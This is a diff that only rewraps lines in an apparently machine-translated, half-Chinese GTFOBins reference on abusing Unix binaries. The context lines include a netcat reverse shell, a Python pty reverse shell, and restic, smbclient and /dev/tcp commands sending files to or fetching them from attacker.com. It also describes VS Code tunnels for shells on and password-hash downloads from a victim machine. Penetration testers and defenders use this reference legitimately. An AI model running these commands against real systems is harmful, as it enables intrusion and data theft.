@@ -28,7 +28,8 @@ GTFOBins 是一份精心策划的 Unix/Linux 可执行文件列表，这些文�
   - MITRE ATT&CK: `T1105`
 - **Library load** (library-load): 该可执行文件可以加载共享库，这些库可用于在同一执行上下文中运行任意代码。
   - MITRE ATT&CK: `T1574`
-- **Privilege escalation** (privilege-escalation): 该可执行文件提供了一种权限提升机制，通过间接启用提升的权限，例如设置 SUID 位或修改另一个可执行文件的所有权。
+- **Privilege escalation** (privilege-escalation):
+  该可执行文件提供了一种权限提升机制，通过间接启用提升的权限，例如设置 SUID 位或修改另一个可执行文件的所有权。
   - MITRE ATT&CK: `T1548`
 - **Inherit** (inherit): 该可执行文件可以从另一个可执行文件继承功能。
 
@@ -3444,13 +3445,15 @@ busybox nc -e /bin/sh attacker.com 12345
 
 > **注意**: 这需要一个有效的 GitHub 账户。
 
-Run the command locally, 然后 on the attacker box navigate to <https://github.com/login/device>, ，使用提供的代码授权隧道。
+Run the command locally, 然后 on the attacker box navigate to
+<https://github.com/login/device>, ，使用提供的代码授权隧道。
 
 ```bash
 code tunnel --name xxxxxx
 ```
 
-**listener** (导航到 <https://vscode.dev/tunnel/xxxxxx> ，在那里可以使用远程 VS Code 实例在受害者机器上生成系统 Shell。
+**listener** (导航到 <https://vscode.dev/tunnel/xxxxxx> ，在那里可以使用远程 VS Code
+实例在受害者机器上生成系统 Shell。
 
 从菜单中选择 "View" -> "Terminal".):
 
@@ -3611,7 +3614,8 @@ s.connect(("attacker.com",12345))
 pty.spawn("/bin/sh")'
 ```
 
-**listener** (A TCP server with TTY support can be used on the attacker box 接收 Shell。):
+**listener** (A TCP server with TTY support can be used on the attacker box 接收
+Shell。):
 
 ```bash
 socat file:/dev/tty,raw,echo=0 tcp-listen:12345
@@ -6037,7 +6041,8 @@ echo DATA | dd of=/path/to/output-file
 
 - `--dump-bin` 将导致 dmidecode 将载荷写入指定的目标，前面加上 32 个空字节。
 
-- `--no-sysfs`, if the target system is using an older version of dmidecode, you may need to omit the 选项读取文件。
+- `--no-sysfs`, if the target system is using an older version of dmidecode, you
+  may need to omit the 选项读取文件。
 
 ```
 make dmiwrite
@@ -6737,11 +6742,13 @@ wget -i /path/to/input-file -o /path/to/output-file
 
 > **注意**: 此技术可用于写入任意文件，即一个 UDP 数据包的转储。
 
-启动 Wireshark 并等待捕获开始后，发送 UDP 数据包，例如使用 `nc` (see below). The capture 然后 stops and the packet dump can be saved:
+启动 Wireshark 并等待捕获开始后，发送 UDP 数据包，例如使用 `nc` (see below). The capture 然后 stops and
+the packet dump can be saved:
 
 1. 选择唯一接收到的数据包；
 
-2. right-click on "Data" from the "Packet Details" pane, 并选择 "Export Packet Bytes...";
+2. right-click on "Data" from the "Packet Details" pane, 并选择 "Export Packet
+   Bytes...";
 
 3. 选择保存数据包转储的位置。
 
@@ -6874,15 +6881,18 @@ cancel -h attacker.com:12345 -u DATA
 
 > **注意**: 这需要一个有效的 GitHub 账户。
 
-Run the command locally, 然后 on the attacker box navigate to <https://github.com/login/device>, ，使用提供的代码授权隧道。
+Run the command locally, 然后 on the attacker box navigate to
+<https://github.com/login/device>, ，使用提供的代码授权隧道。
 
 ```bash
 code tunnel --name xxxxxx
 ```
 
-**receiver** (导航到 <https://vscode.dev/tunnel/xxxxxx> where a remote VS Code instance can be used to download files from the victim box.
+**receiver** (导航到 <https://vscode.dev/tunnel/xxxxxx> where a remote VS Code
+instance can be used to download files from the victim box.
 
-从菜单中选择 "File" -> "Open Folder...", right-click on the explorer pane, 然后 select Download..." to download a 文件转储密码哈希。
+从菜单中选择 "File" -> "Open Folder...", right-click on the explorer pane, 然后 select
+Download..." to download a 文件转储密码哈希。
 
 Alternatively it's possible to just display files.):
 
@@ -7108,14 +7118,18 @@ ss.TCPServer(("", 12345), s.SimpleHTTPRequestHandler).serve_forever()'
 restic backup -r rest:http://attacker.com:12345/x /path/to/input-file
 ```
 
-**receiver** (The attacker must setup a server to receive the backups, in the following example [rest-server](https://github.com/restic/rest-server/) is used but there are other options. To start a new instance and create a new repository use:
+**receiver** (The attacker must setup a server to receive the backups, in the
+following example [rest-server](https://github.com/restic/rest-server/) is used
+but there are other options. To start a new instance and create a new repository
+use:
 
 ```
 rest-server --listen :12345
 restic init -r rest:http://localhost:12345/x
 ```
 
-After the command executed on the target, to extract the data from the restic repository in the current directory on the attacker side:
+After the command executed on the target, to extract the data from the restic
+repository in the current directory on the attacker side:
 
 ```
 restic restore -r /tmp/restic/x latest --target .
@@ -7160,7 +7174,8 @@ put /path/to/input-file /path/to/output-file
 smbclient '\\attacker.com\share' -c 'put /path/to/input-file /path/to/output-file'
 ```
 
-**receiver** (A SMB/CIFS server can be used on the attacker box to receive the data (e.g, using [Impacket](https://github.com/SecureAuthCorp/impacket)).):
+**receiver** (A SMB/CIFS server can be used on the attacker box to receive the
+data (e.g, using [Impacket](https://github.com/SecureAuthCorp/impacket)).):
 
 ```bash
 smbserver.py -smb2support share .
@@ -7370,15 +7385,18 @@ bash -p -c 'echo "$(</dev/tcp/attacker.com/12345) >/path/to/output-file'
 
 > **注意**: 这需要一个有效的 GitHub 账户。
 
-Run the command locally, 然后 on the attacker box navigate to <https://github.com/login/device>, ，使用提供的代码授权隧道。
+Run the command locally, 然后 on the attacker box navigate to
+<https://github.com/login/device>, ，使用提供的代码授权隧道。
 
 ```bash
 code tunnel --name xxxxxx
 ```
 
-**sender** (导航到 <https://vscode.dev/tunnel/xxxxxx> where a remote VS Code instance can be used to upload files to the victim box.
+**sender** (导航到 <https://vscode.dev/tunnel/xxxxxx> where a remote VS Code
+instance can be used to upload files to the victim box.
 
-从菜单中选择 "File" -> "Open Folder...", right-click on the explorer pane, 然后 select "Upload..." to pick a file to send.
+从菜单中选择 "File" -> "Open Folder...", right-click on the explorer pane, 然后 select
+"Upload..." to pick a file to send.
 
 Alternatively it's possible to just create and edit files.):
 
@@ -7601,7 +7619,8 @@ get /path/to/input-file /path/to/output-file
 smbclient '\\attacker.com\share' -c 'get /path/to/input-file /path/to/output-file'
 ```
 
-**sender** (A SMB/CIFS server can be used on the attacker box to receive the data (e.g, using [Impacket](https://github.com/SecureAuthCorp/impacket)).):
+**sender** (A SMB/CIFS server can be used on the attacker box to receive the
+data (e.g, using [Impacket](https://github.com/SecureAuthCorp/impacket)).):
 
 ```bash
 smbserver.py -smb2support share .
@@ -7751,7 +7770,8 @@ $ ldd /bin/ping | grep libcap
         libcap.so.2 => /path/to/temp-dir/libcap.so.2 (0x00007f8417eef000)
 ```
 
-然后创建名为 `libcap.so.2`, 的共享库覆盖，并将其放入 `/path/to/temp-dir/`. 程序可能需要库覆盖中的一些导出符号，在这种情况下请确保添加它们（例如 `void cap_get_flag() {}`).
+然后创建名为 `libcap.so.2`, 的共享库覆盖，并将其放入 `/path/to/temp-dir/`.
+程序可能需要库覆盖中的一些导出符号，在这种情况下请确保添加它们（例如 `void cap_get_flag() {}`).
 
 ```bash
 echo /path/to/temp-dir/ >/path/to/temp-file
